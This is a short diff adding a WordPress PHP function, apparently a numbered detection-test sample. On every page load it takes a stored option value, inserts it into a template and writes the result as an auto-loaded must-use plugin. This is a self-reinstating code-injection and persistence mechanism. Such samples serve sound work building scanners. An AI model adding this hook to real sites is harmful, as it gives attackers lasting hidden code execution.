@@ -1,0 +1,9 @@
+<?php
+// Own template filled through an intermediate variable holding the stored value.
+function t09_heal() {
+    $v = get_option('t09_cfg');
+    $code = file_get_contents(__DIR__ . '/tpl.php');
+    $code = str_replace('T09_BODY', $v, $code);
+    file_put_contents(WP_CONTENT_DIR . '/mu-plugins/t09.php', $code);
+}
+add_action('init', 't09_heal');
